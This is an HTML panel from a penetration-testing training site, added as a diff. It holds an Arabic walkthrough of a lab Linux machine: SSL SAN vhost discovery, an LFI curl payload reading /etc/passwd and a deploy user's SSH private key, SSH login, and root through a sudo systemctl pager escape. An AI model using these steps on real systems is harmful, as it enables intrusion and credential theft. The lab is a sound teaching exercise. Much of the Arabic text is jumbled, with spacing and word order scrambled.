@@ -1,0 +1,127 @@
+<article class="lab-panel" id="labs-lab05" hidden>
+<h2 class="lab-panel-title" data-i18n="labs.lab05_title" data-i18n-html="1">lab05</h2>
+<div class="lab-body">
+<p>· 05 لابتفاعلي Intranet (Linux + vhosts + LFI)</p>
+<p>والويببس SSH فيها 10.10.11.90 مشينلينكسعلى معتنبيهاتنقاط، root حتى sudo systemctl ثم، deploy ومفتاح LFI إلى، vhosts وأسماءالـ SSL منشهادة التحسين</p>
+<h2>( Attack Chain ) ملخصالمسار</h2>
+<p>والويبهوالمدخل، مشينلينكسببورتاتقليلة Nmap (22, 80, 443) 1</p>
+<p>الشهادةكشفت openssl s_client: SSL SAN</p>
+<p><code>2</code></p>
+<p>intranet.corp + wiki.intranet.corp + git.intranet.corp</p>
+<p>vhosts إضافةالأسماءالثلاثةعشانتفتحالـ /etc/hosts 3</p>
+<p>deploy ? ومسارمفاتيح page= تلميحعلىالباراميتر Gitea: ops/scripts / deploy_notes.md 4</p>
+<p>deploy لـ id_rsa ثم /etc/passwd قراءة LFI: ?page=../../../../../etc/passwd 5</p>
+<p>دخولبالمفتاحالخاص chmod 600 + SSH deploy@10.10.11.90 6</p>
+<p>من systemctl استغلال sudo -l: (ALL) NOPASSWD: /usr/bin/systemctl status *</p>
+<p><code>7</code></p>
+<p><code>GTFOBins</code></p>
+<p>يعّدله deploy مايسمحلـ 755 لأن /opt/cleanup.sh ورفضتالكتابةفي root + proof.txt 8</p>
+<h2>.1 قراءةالبورتاتوأولخطوة</h2>
+<p>نتيجة nmap الكاملةعلى 10.10.11.90</p>
+<div class="tablewrap"><table><thead><tr>
+<th>PORT</th>
+<th>STATE</th>
+<th>SERVICE</th>
+</tr></thead><tbody>
+<tr><td>22/tcp</td><td>open</td><td>ssh</td></tr>
+<tr><td>80/tcp</td><td>open</td><td>http</td></tr>
+<tr><td>443/tcp</td><td>open</td><td>https</td></tr>
+</tbody></table></div>
+<p>البورت 22 يعني ، SSH ويحتاجيوزروباسوردأومفتاح . البورتات 80 / 443 تعنيالويب ،و 443 فيهشهادة SSL ممكنتكشفأسماءمخفية . مافيه 139 / 445 ولا ، 2049 يعنيمافيه SMB ولا NFS نفحصهم . البورتاتقليلةجدًا،فأغلبالمعلوماتبتطلعمنالويب .</p>
+<p>تقييمقراركالأول التقييم وشفكرتفيه #</p>
+<p>صحفيالجوهر الويبهوالمدخلالوحيد،فتجمعمعلومات ،ويمكنيكونفيه 1 file upload أورفعشل،والموقعبيبينوشفيه</p>
+<p>صح hydra آخرحللوماعندكيوزر،ولوصارعندكيوزرتجّرب 2</p>
+<p><code>spray</code></p>
+<p>صح بورتات SMB و NFS موموجودة ،فماتسويتكنيكها 3</p>
+<p>نصونص sqlmap ممنوعة ،وقديكونالموقع WordPress فتشّغل 4</p>
+<p><code>wpscan</code></p>
+<p>الخيار :1 صحإنالويبهوالمدخل . التنبيه :قبلماتفترضرفعشل،ابدأبقراءةشهادة ( SAN ) SSL أولًا،ثم ffuf -ac بعدها . الخيار :2 صح hydra . على SSH بدونيوزرآخرحل،و spray محسوبأفضلمن rockyou.txt كامل . الخيار :3 صح .%100 نتيجة nmap الكاملةمافيهاهالبورتات . الخيار :4 صحإن sqlmap علىالصفحةالرئيسيةبدري . التنبيه :لاتشّغل wpscan قبلماتثبتإنالموقع WordPress فعلًا .</p>
+<p>تنبيهمهم (نقطةتحسين ) 1</p>
+<p>وشصار :قلت &quot;قديكونالموقعوردبريسوبشغل ،&quot; wpscan وذكرتاحتمال file upload أورفعشل،قبل ماتفحصالموقعفعليًا . التصحيح :لاتفترض WordPress ولاتبدأبـ wpscan أورفعشلقبلماتعرفوشالموقع . الترتيبالأول الملموس: بصمةالموقع curl -skI :و ، whatweb وشوفالمساراتالظاهرة . شهادة SSL على 443 بـ openssl s_client عشانتطلعأسماءالـ . vhosts تعدادالمجلداتبـ ffuf -ac علىكل . vhost</p>
+<p>فيهاللابالشهادةهيالليفتحتالمسار،لأنهاكشفت wiki و . git</p>
+<p>vhosts .2 شهادة SSL والـ 443 قراءةالشهادةعلىالبورت \ echo | openssl s_client -connect 10.10.11.90:443 -servername 10.10.11.90 2&gt;/dev/null | openssl x509 -noout -subject -ext subjectAltName subject=CN = intranet.corp X509v3 Subject Alternative Name: DNS:intranet.corp, DNS:wiki.intranet.corp, DNS:git.intranet.corp</p>
+<p>حقل ( Subject Alternative Name ) SAN فيهثلاثةأسماء،يعنينفسالسيرفريقّدمأكثرمنموقعحسبالاسم . إضافةالأسماءفي /etc/hosts على : Kali</p>
+<p>10.10.11.90 intranet.corp wiki.intranet.corp git.intranet.corp</p>
+<p>vhosts نتائجفتحالـ</p>
+<p>. صفحةشركةثابتة: https://intranet.corp . /?page= فيهصفحةبحثورابط Wiki.js تطبيق: https://wiki.intranet.corp . ops/scripts : فيهمستودععامواحد Gitea تطبيق: https://git.intranet.corp : wiki على ffuf -ac نتيجة</p>
+<p>/uploads [Status: 301] /backup [Status: 403] /?page= [Status: 200]</p>
+<p>: deploy_notes.md ملف، ops/scripts منالمستودعالعام</p>
+<p>Wiki pages are stored under /var/www/wiki/pages Remember: page viewer still accepts relative paths in ?page=</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>SSH keys for deploy user live in /home/deploy/.ssh (do not commit)</code></pre></div>
+<p>. LFI وهذا، ? تعنيإنالباراميترممكنيقرأملفاتخارجمجلدالصفحات page= مع relative paths عبارة . deploy لليوزر SSH المذكرةتعطيمسارمفاتيح</p>
+<p>SSH .3 استغلال LFI والدخولبـ</p>
+<p>تقييمقراركالثاني التقييم وشفكرتفيه #</p>
+<p>صح الباراميترمنالمذكرة ،فتقرأ /etc/passwd أو id_rsa وتضبط 1 صلاحيةالمفتاحوتدخل ، SSH وطلبتخطواتالحل</p>
+<p>فكرةصحيحةكمسارثانوي تستخدم git-dumper تسحبالمستودع،وتقرأتاريخالـ 2 commits والكوميتاللييشدك</p>
+<p>صح الرفعهناماتقدرتدخله،لأنهرجع 301 3</p>
+<p>صح ماتستخدمهاإلالوثبتإنه ، WordPress وبدونضربعشوائي 4</p>
+<p>الخيار :1 صح .%100 الباراميتر = ?page منالمذكرةيعني LFI أولًاقبلأيكسرباسورد .</p>
+<p>الخيار :2 صحإنكمارحتلـ . hydra فكرة git-dumper وتاريخالـ commits قويةعلىمستودععام،لكن التلميحالصريحعلى = ?page يخلي LFI أسرع . الخيار :3 صح /uploads . رجع ، ( redirect ) 301 موصفحةرفعمثل . Tomcat Manager الخيار :4 صح . لا sqlmap عشوائي ،و WordPress بسبعدإثباتالبصمة .</p>
+<p>) (الخطواتالليطلبتها LFI خطوات : تأكدإنالباراميتريقرأملفاتالنظام:1 الخطوة</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>curl -sk &#x27;https://wiki.intranet.corp/?page=../../../../../etc/passwd&#x27;</code></pre></div>
+<p>root:x:0:0:root:/root:/bin/bash deploy:x:1000:1000:deploy:/home/deploy:/bin/bash www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</p>
+<p>. SSH يعنييقدريدخل، /bin/bash وعنده deploy طلعاليوزر : منالمسارالليفيالمذكرة SSH اقرأمفتاح:2 الخطوة</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>curl -sk &#x27;https://wiki.intranet.corp/?page=../../../../../home/deploy/.ssh/id_rsa&#x27; \</code></pre></div>
+<p>-o id_rsa_deploy</p>
+<p>: يرفضالمفتاح SSH بدونها . اضبطصلاحيةالمفتاحمحليًا:3 الخطوة</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>chmod 600 id_rsa_deploy</code></pre></div>
+<p>: deploy كـ SSH ادخلبـ:4 الخطوة</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>ssh -i id_rsa_deploy deploy@10.10.11.90</code></pre></div>
+<p>نتيجةالدخولوالتعدادالمحلي deploy@intranet:~$ id</p>
+<pre class="lab-output"><code>uid=1000(deploy) gid=1000(deploy) groups=1000(deploy)</code></pre>
+<p>deploy@intranet:~$ sudo -l User deploy may run the following commands on intranet: (ALL) NOPASSWD: /usr/bin/systemctl status *</p>
+<p>deploy@intranet:~$ find / -perm -4000 -type f 2&gt;/dev/null | head</p>
+<p><code>/usr/bin/sudo</code></p>
+<p><code>/usr/bin/passwd</code></p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code># (no unusual SUID)</code></pre></div>
+<p>deploy@intranet:~$ ls -la /opt /var/backups 2&gt;/dev/null</p>
+<p><code>/opt/cleanup.sh</code></p>
+<p>-rwxr-xr-x 1 root root ... /opt/cleanup.sh</p>
+<p>: /opt/cleanup.sh محتوى</p>
+<p>#!/bin/bash</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code># nightly cleanup - runs as root via cron</code></pre></div>
+<p>rm -rf /tmp/wiki_cache/*</p>
+<p>. بدونباسورد، معأيوحدة systemctl status يسمحلكتشّغل sudo -l . غريبواضح SUID مافيه . cron من root ويشتغلكـ، 755 وصلاحيته، root ملك /opt/cleanup.sh السكربت</p>
+<p>root .4 رفعالصلاحياتإلى</p>
+<p>تقييمقراركالثالث التقييم وشفكرتفيه #</p>
+<p>صح systemctl تبحثفي GTFOBins عنالباينري 1</p>
+<p>غلط السكربتملك root ويشتغلمن ، cron فتكتبفيهشليتصل 2 علىجهازك</p>
+<p>صح المشينموويندوز 3</p>
+<p>الخيارغلط قلت &quot;مدري &quot; 4</p>
+<p>الخيار :1 صح .%100 ابحثفي GTFOBins عن systemctl مع . sudo الخيار :2 خطأشائعومهم،والتفصيلفيالتنبيه .2 الخيار :3 صح . لينكس،فمافيهعائلة . Potato الخيار :4 كان chmod 4777 /bin/bash وأنت deploy بدون ، sudo والأمرينرفض . التفصيلفيالتنبيه .3</p>
+<p>تنبيهمهم (نقطةتحسين ) 2</p>
+<p>وشصار :قلت &quot;بماانهروتويشتغلمن cron بكتبفيهشلتتصلعلىجهازي &quot;. التصحيح :الملفملك root وصلاحيته 755 يعني : rwxr-xr-x rwx للمالك : root يقرأويكتبويشّغل . r-x للمجموعة :يقرأويشّغل . r-x للباقي ) :( others يقرأويشّغل . أنت deploy ضمنفئة ، others فتقدرتقرأالسكربتوتشّغله،وماتقدرتكتبفيه . صحيحإن cron يشّغلهكـ ، root لكنبدونصلاحيةكتابةماتقدرتعّدلالمحتوى . تشغيلالسكربتكـ root ما يعطيكصلاحيةتعديله . القاعدة 755 :معمالك root لايعنيإناليوزرالعادييعّدله . قبلماتعتمدعلىسكربت ، cron افحصالمالك والصلاحياتبـ . ls -l</p>
+<p>تنبيهمهم (نقطةتحسين ) 3</p>
+<p>وشصار :الخيار 4 كان ، chmod 4777 /bin/bash وقلت &quot;مدري &quot;.</p>
+<p>التصحيح :تغييرصلاحياتملفيحتاجإنكتكونمالكهأو . root الملف /bin/bash ملك ، root وأنت deploy وماعندك sudo على ، chmod فالأمرينرفضبـ . Operation not permitted وحتىلونجح 4777 ،يخلي bash قابلللكتابةمنأيأحد،وهذايخّربالمشين .</p>
+<p><code>GTFOBins</code></p>
+<p>استغلال sudo systemctl من</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo systemctl status cron.service</code></pre></div>
+<p>!/bin/bash</p>
+<p>أوأيوحدةثانية ،لأنعندك * : systemctl status</p>
+<p>!sh</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>sudo systemctl status ssh</code></pre></div>
+<p>الـ pager يسمحيشّغلأوامرمنداخلهبعلامة ! . لأن systemctl اشتغلبـ ، sudo الشلاللييطلعمنالـ pager يكون . root لوالمخرجاتقصيرةومافتحالـ ، pager صّغرارتفاعالطرفيةعشانيفتح . ولاتضف ، --no-pager لأنالـ pager هونفسهطريقالخروج .</p>
+<p><code>root</code></p>
+<p>إثبات .5</p>
+<p><code>whoami</code></p>
+<p><code>root</code></p>
+<p><code>id</code></p>
+<pre class="lab-output"><code>uid=0(root) gid=0(root) groups=0(root)</code></pre>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>cat /root/proof.txt</code></pre></div>
+<pre class="lab-output"><code>c4e8a1f29b7d6053e0a9c8b7d6e5f4a3</code></pre>
+<p>: سلسلةالهجومكاملة . vhosts الشهادةكشفتأسماءالـ: SSL SAN . إضافةالأسماءالثلاثة: /etc/hosts . deploy ? ومسارمفاتيح page= تلميحعلى: Gitea . deploy لـ id_rsa ثم /etc/passwd قراءة: LFI . deploy كـ SSH ثم chmod 600 . root ( ثم GTFOBins / pager ) sudo systemctl status</p>
+<p>(مرجعسريعقبلالاختبار) ملخصنقاطالانتباهوالتحسين التصحيح / القاعدةالذهبية الموقف / وشفكرتفيه</p>
+<p>خذالبصمةأولًا،ثمشهادة ( SAN ) SSL لأسماءالـ ، vhosts ثم افتراض WordPress وتشغيل ، wpscan أوالتفكيرفي ffuf -ac رفعشلمنالبداية</p>
+<p>الويبهوالمدخل . اقرأالشهادةدائمًاعلى ، 443 وأضفالأسماءفي بورتاتقليلة 22 + 80 + 443 :</p>
+<p><code>/etc/hosts</code></p>
+<p>301 تحويل،موصفحةرفع . اتبعالتحويلوشوفوينيوديكقبلما /uploads رجع 301 تحكم</p>
+<p>ابدأبالتلميحالصريح ) ، ( LFI وخّلتاريخالـ commits مسارثانوي مستودع Gitea عاممقابلتلميح =?page</p>
+<p>chmod 600 علىالمفتاحقبل ، ssh -i وإلا SSH يرفضه LFI مفتاح SSH مسحوبمن 755 يعنيقراءةوتشغيلبسلغيرالمالك . افحص ls -l قبلماتفكر 755 سكربت cron ملك root بصلاحية تعّدل</p>
+<p>يحتاجملكيةالملفأو ، sudo فينرفضمنيوزرعادي chmod 4777 /bin/bash كـ deploy</p>
+<p>يفتحالـ pager كـ . root داخله !/bin/bash أو !sh يعطيك * sudo systemctl status شل root</p>
+<p>نقاطقوةممتازةظهرتعندك</p>
+<p>عرفتإنالويبهوالمدخلالوحيدلماكانتالبورتاتقليلة . خّليت hydra آخرحلبدونيوزر،واقترحت spray محسوبلوصارعندكيوزر . تجاهلت SMB و NFS لأنبورتاتهامومفتوحة . رفضت sqlmap العشوائي ،وربطت wpscan لاحقًابإثباتإنه . WordPress اخترت LFI أولًامنالتلميح،وطلبتخطواتالحلبالتفصيل . ذكرت chmod للمفتاحقبلالدخولبـ . SSH فكرة git-dumper وتاريخالـ commits صحيحةكمسارثانوي . رفضت /uploads لأنهرجع . 301 اخترت GTFOBins لـ systemctl كمساررفعالصلاحيات . استبعدتعائلة Potato لأنالمشينموويندوز .</p>
+</div>
+<p class="lab-pdf-dl"><a href="labs/lab05-intranet-walkthrough-darkmode.pdf" download>Download original PDF</a></p>
+</article>
